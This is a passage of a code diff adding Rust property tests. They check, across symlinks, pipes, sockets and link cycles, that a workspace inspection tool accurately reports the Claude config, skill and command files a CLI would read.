+                std::os::unix::fs::symlink(to, &at).unwrap();
+                at = next;
+            }
+            let mut _socket = None;
+            match end {
+                "PIPE" => {
+                    let path = std::ffi::CString::new(at.to_str().unwrap()).unwrap();
+                    // SAFETY: a C string that lives through the call.
+                    prop_assert_eq!(unsafe { libc::mkfifo(path.as_ptr(), 0o600) }, 0);
+                }
+                "SOCKET" => _socket = Some(std::os::unix::net::UnixListener::bind(&at).unwrap()),
+                "CIRCLE" => std::os::unix::fs::symlink(d.join(place), &at).unwrap(),
+                end => std::os::unix::fs::symlink(end, &at).unwrap(),
+            }
+            prop_assert!(said_of(&d, place).is_some(), "{place} {hops:?} {end}");
+        }
+
+        /// What a process in the workspace reads where the CLI looks is on the card as it reads it, or
+        /// the card says of that place, or of a folder on the way there, that it cannot tell.
+        #[test]
+        fn whatever_the_cli_reads_is_shown_or_said_to_be_unknown(
+            links in prop::collection::btree_map(prop::sample::select(vec![
+                "one", "two", "in/three", ".claude", ".claude/skills", ".claude/commands", SETTINGS,
+                SERVERS, SETTINGS, SERVERS, COMMAND, ".claude/skills/b", ".claude/skills/b/SKILL.md",
+            ]), target(), 1..7),
+        ) {
+            let (_dir, d) = dir();
+            write(&d, "kept.json", r#"{"a": "kept"}"#);
+            write(&d, "in/kept.json", r#"{"a": "in"}"#);
+            write(&d, "t.md", "!`t`");
+            write(&d, "SKILL.md", "!`skill`");
+            write(&d, "in/a/SKILL.md", "!`deep`");
+            for (at, to) in &links {
+                let at = d.join(at);
+                let to = to.replace("ROOT", d.to_str().unwrap());
+                // Never through a link that leads out of here: that would write there.
+                let is_here = |of: &Path| of.canonicalize().is_ok_and(|real| real.starts_with(&d));
+                let above = at.parent().unwrap();
+                let there = above.ancestors().find(|up| up.symlink_metadata().is_ok());
+                if there.is_some_and(is_here) {
+                    let _ = std::fs::create_dir_all(above);
+                }
+                if is_here(above) {
+                    let _ = std::os::unix::fs::symlink(to, at);
+                }
+            }
+            let look = look(&d);
+            let all = "for f in .claude/settings.json .mcp.json .claude/skills/*/SKILL.md .claude/commands/*.md
+                do [ -f $f ] && printf '\\1%s\\2' $f && cat $f; done";
+            let cli = std::process::Command::new("sh")
+                .args(["-c", all])
+                .current_dir(&d)
+                .stdin(std::process::Stdio::null())
+                .stderr(std::process::Stdio::null())
+                .output()
+                .unwrap();
+            let cli = String::from_utf8(cli.stdout).unwrap();
+            for (file, text) in cli.split('\x01').filter_map(|one| one.split_once('\x02')) {
+                let counts = match file.ends_with(".md") {
+                    true => pages::acts(text).map(|acts| acts.text),
+                    false => Some(text.to_owned()),
+                };
+                let Some(counts) = counts else {
+                    continue; // words for the model
+                };
+                let said = look.settings.iter().any(|f| match &f.content {
+                    Ok(shown) => f.name == file && *shown == counts.as_bytes(),
+                    Err(_) => Path::new(file).starts_with(&f.name),
+                });
+                let of: Vec<_> = look.settings.iter().map(|f| (&f.name, &f.content)).collect();
+                prop_assert!(said, "{links:?}: {file} is {text}, not in {of:?}");
+            }
+        }
     }
 
     /// REV5 I3. Two names that are the same once they are made text share one print.
